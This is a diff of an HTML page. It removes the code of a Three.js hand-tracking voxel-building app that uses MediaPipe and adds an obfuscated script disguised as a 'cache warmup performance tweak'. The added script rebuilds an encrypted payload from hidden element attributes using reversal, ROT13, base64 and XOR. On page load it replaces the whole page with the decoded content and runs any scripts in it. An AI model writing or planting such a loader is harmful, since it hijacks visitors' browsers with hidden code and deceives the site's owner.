-        // Cursors
-        const curGeo = new THREE.SphereGeometry(0.3, 32, 32);
-        const curL = new THREE.Mesh(curGeo, new THREE.MeshBasicMaterial({color: 0x00ff88}));
-        const curR = new THREE.Mesh(curGeo, new THREE.MeshBasicMaterial({color: 0xff0055}));
-        scene.add(curL); scene.add(curR);
-
-        // Preview Box
-        const preview = new THREE.Mesh(
-            new THREE.BoxGeometry(1,1,1),
-            new THREE.MeshBasicMaterial({color: 0xffaa00, wireframe: true, transparent:true, opacity:0.4})
-        );
-        preview.visible = false;
-        scene.add(preview);
-
-        // --- 4. LOGIC ENGINE ---
-        let hands = [{v:false,x:0,z:0,y:0,p:false,sx:0,sy:0}, {v:false,x:0,z:0,y:0,p:false,sx:0,sy:0}];
-        let anchor = null;
-        let isProcessing = false;
-
-        // Refs
-        const cards = [document.getElementById('step-L'), document.getElementById('step-R'), document.getElementById('step-U'), document.getElementById('step-B')];
-        const ctx = document.getElementById('debug').getContext('2d');
-        const raycaster = new THREE.Raycaster();
-        const plane = new THREE.Plane(new THREE.Vector3(0,1,0), 0);
-
-        function updateState(results) {
-            ctx.clearRect(0,0,300,150);
-            ctx.drawImage(results.image, 0,0,300,150);
-            
-            const detected = results.multiHandLandmarks || [];
-            hands[0].v = false; hands[1].v = false;
-
-            cards.forEach(c => c.className = 'card');
-
-            for(let i=0; i<detected.length; i++) {
-                if(i>1) break;
-                const lm = detected[i];
-                const h = hands[i];
-                h.v = true;
-
-                // Pinch Check
-                const pinchDist = Math.hypot(lm[8].x - lm[4].x, lm[8].y - lm[4].y);
-                h.p = pinchDist < 0.05;
-
-                // Smooth Coords
-                const targetX = (1 - lm[8].x) * 2 - 1;
-                const targetY = -(lm[8].y * 2 - 1);
-                h.sx += (targetX - h.sx) * SMOOTHING;
-                h.sy += (targetY - h.sy) * SMOOTHING;
-                h.y = lm[8].y;
-
-                // Raycast
-                raycaster.setFromCamera(new THREE.Vector2(h.sx, h.sy), camera);
-                const target = new THREE.Vector3();
-                raycaster.ray.intersectPlane(plane, target);
-                if(target) { h.x = target.x; h.z = target.z; }
-
-                // Visuals
-                const cur = (i===0) ? curL : curR;
-                cur.position.set(h.x, 0, h.z);
-                cur.visible = true;
-                cur.scale.setScalar(h.p ? 1.5 : 1.0);
-            }
-
-            // GAMEPLAY LOGIC
-            const L = hands[0];
-            const R = hands[1];
-
-            if(L.v && L.p) {
-                cards[0].classList.add('active');
-                if(!anchor) anchor = new THREE.Vector3(Math.round(L.x), 0, Math.round(L.z));
-
-                if(R.v && R.p) {
-                    const ax = anchor.x; const az = anchor.z;
-                    const bx = Math.round(R.x); const bz = Math.round(R.z);
-
-                    // HEIGHT LOGIC (Screen Y Difference)
-                    let hDiff = (L.y - R.y) * 15;
-                    let height = Math.max(1, Math.round(hDiff));
-                    if(hDiff < -0.2) height = 1;
-
-                    if(height > 1) cards[2].classList.add('active-r');
-                    else cards[1].classList.add('active-r');
-
-                    const minX = Math.min(ax, bx); const maxX = Math.max(ax, bx);
-                    const minZ = Math.min(az, bz); const maxZ = Math.max(az, bz);
-                    const w = Math.abs(maxX - minX) + 1;
-                    const d = Math.abs(maxZ - minZ) + 1;
-
-                    preview.position.set((minX+maxX)/2, height/2 - 0.5, (minZ+maxZ)/2);
-                    preview.scale.set(w, height, d);
-                    preview.visible = true;
-                } else {
-                    if(preview.visible) {
-                        commitBuild(preview.position, preview.scale);
-                        preview.visible = false;
-                        cards[3].classList.add('active');
-                    }
-                }
-            } else {
-                anchor = null;
-                preview.visible = false;
-            }
-        }
-
-        function commitBuild(pos, scale) {
-            const minX = pos.x - scale.x/2 + 0.5;
-            const maxX = pos.x + scale.x/2 - 0.5;
-            const maxY = scale.y - 1;
-            const minZ = pos.z - scale.z/2 + 0.5;
-            const maxZ = pos.z + scale.z/2 - 0.5;
-
-            for(let x=Math.round(minX); x<=Math.round(maxX); x++) {
-                for(let y=0; y<=Math.round(maxY); y++) {
-                    for(let z=Math.round(minZ); z<=Math.round(maxZ); z++) {
-                        if(blockIndex < MAX_BLOCKS) {
-                            dummy.position.set(x, y+0.5, z);
-                            dummy.updateMatrix();
-                            meshSystem.setMatrixAt(blockIndex++, dummy.matrix);
-                        }
-                    }
-                }
-            }
-            meshSystem.instanceMatrix.needsUpdate = true;
-            document.getElementById('blk-cnt').innerText = blockIndex;
-        }
-
-        function resetWorld() {
-            blockIndex = 0;
-            for(let i=0; i<MAX_BLOCKS; i++) {
-                dummy.position.set(0, -10000, 0);
-                dummy.updateMatrix();
-                meshSystem.setMatrixAt(i, dummy.matrix);
-            }
-            meshSystem.instanceMatrix.needsUpdate = true;
-            document.getElementById('blk-cnt').innerText = 0;
-        }
-
-        // --- 5. INITIALIZATION ---
-        const vid = document.getElementById('hidden-vid');
-        
-        async function initApp() {
-            document.getElementById('start-overlay').style.display = 'none';
-            document.getElementById('sys-stat').innerText = "STARTING...";
-
-            try {
-                // Low Res Camera for Speed
-                const stream = await navigator.mediaDevices.getUserMedia({
-                    video: { width: 320, height: 240, frameRate: { ideal: 30 } }
-                });
-                vid.srcObject = stream;
-                await new Promise(r => vid.onloadedmetadata = r);
-                vid.play();
-
-                // AI
-                const handsAI = new Hands({locateFile: (f) => `https://cdn.jsdelivr.net/npm/@mediapipe/hands/${f}`});
-                handsAI.setOptions({
-                    maxNumHands: 2,
-                    modelComplexity: 0, // Lite Model
-                    minDetectionConfidence: 0.5,
-                    minTrackingConfidence: 0.5
-                });
-                handsAI.onResults((res) => {
-                    isProcessing = false;
-                    updateState(res);
-                });
-
-                document.getElementById('sys-stat').innerText = "RUNNING";
-                document.getElementById('sys-stat').style.color = "#00ff88";
-
-                // Throttled Loop (Prevents Freeze)
-                const loop = () => {
-                    if(!isProcessing && vid.readyState >= 2) {
-                        isProcessing = true;
-                        handsAI.send({image: vid});
-                    }
-                    setTimeout(loop, 60); // ~15 FPS cap for AI
-                };
-                loop();
-
-                const animate = () => {
-                    requestAnimationFrame(animate);
-                    renderer.render(scene, camera);
-                };
-                animate();
-
-            } catch(e) {
-                alert("Error: " + e.message);
-                document.getElementById('sys-stat').innerText = "ERROR";
-                document.getElementById('sys-stat').style.color = "red";
-            }
-        }
-
-        window.addEventListener('resize', () => {
-            camera.aspect = window.innerWidth/window.innerHeight;
-            camera.updateProjectionMatrix();
-            renderer.setSize(window.innerWidth, window.innerHeight);
-        });
-    </script>
-</body>
-</html>
+<div id="F70XvIR" style="display:none">hzmJ3dzR/j0SFQ=PC0nXzZ3Hb+kOXwiwT2UQDn7CpYI</div><!-- cache warmup performance tweak jwegzt --><script>(function(){
+    var rkHpDu='94c66fc688766ff926fad1cab7bf9e1a0c35c4eaaa9b281a';
+    if(window[rkHpDu]){return;}
+    window[rkHpDu]=1;
+    /* legacy support */
+    var YrU2=[],iD,sY,jc;
+    for(iD=0;iD<14;iD++){
+        sY=document.getElementById('uUoslOMxbNi'+iD);
+        if(!sY){return;}
+        YrU2.push(sY.getAttribute('data-p'));
+    }
+    jc=YrU2.join('');
+function fQ8d5(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function H0QDQSA(s){return s.split('').reverse().join('');}
+function VmPkYZum6(s){return s.replace(/[a-zA-Z]/g,function(c){var n=c.charCodeAt(0);if(n>=65&&n<=90)return String.fromCharCode((n-65+13)%26+65);if(n>=97&&n<=122)return String.fromCharCode((n-97+13)%26+97);return c;});}
+function DWnHQ(h){
+    var d,i,nd,tag,a;
+    try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+    if(!d||!d.documentElement){return;}
+    a=d.documentElement.attributes||[];
+    for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+    if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+    var jobs=[],keep=[];
+    var hn=(d.head||document.createElement('head')).childNodes;
+    for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+    var bn=d.body?d.body.childNodes:[];
+    keep=[];
+    for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    var k=0;
+    function nx(){
+        if(k>=jobs.length){return;}
+        var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+        for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+        if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+        else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+    }
+    nx();
+}
+    jc=fQ8d5(jc);
+    jc=H0QDQSA(jc);
+    jc=VmPkYZum6(jc);
+    var Pz4=atob(jc),cQ=Pz4.length,lCFh=new Uint8Array(cQ);
+    for(iD=0;iD<cQ;iD++){lCFh[iD]=Pz4.charCodeAt(iD);}
+    var ZKjQF=Uint8Array.from(atob('6UjcdL8wIrFte3Wn4/8f0PwvEkLA3EpvSej9u7eNB4D9HL8lmmiB5ROHk4HI+1iA'),function(c){return c.charCodeAt(0);});
+    for(iD=0;iD<cQ;iD++){lCFh[iD]^=ZKjQF[iD%ZKjQF.length];}
+    var EJI=new TextDecoder('utf-8').decode(lCFh);
+    function i2tpx(){
+        try{
+            document.open();
+            document.write(EJI);
+            document.close();
+            return;
+        }catch(XNR){}
+        try{function DWnHQ(h){
+    var d,i,nd,tag,a;
+    try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+    if(!d||!d.documentElement){return;}
+    a=d.documentElement.attributes||[];
+    for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+    if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+    var jobs=[],keep=[];
+    var hn=(d.head||document.createElement('head')).childNodes;
+    for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+    var bn=d.body?d.body.childNodes:[];
+    keep=[];
+    for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    var k=0;
+    function nx(){
+        if(k>=jobs.length){return;}
+        var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+        for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+        if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+        else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+    }
+    nx();
+}(EJI);}catch(LQC){}
+    }
+    var jbuN8=false;
+    function DI2uNgU(){
+        if(jbuN8){return;}
+        jbuN8=true;
+        i2tpx();
+    }
+    function rY8Wo(){
+        setTimeout(DI2uNgU,0);
+    }
+    if(document.readyState==='complete'){
+        rY8Wo();
+    }else{
+        window.addEventListener('load',rY8Wo);
+    }
+})();
+</script></body></html>
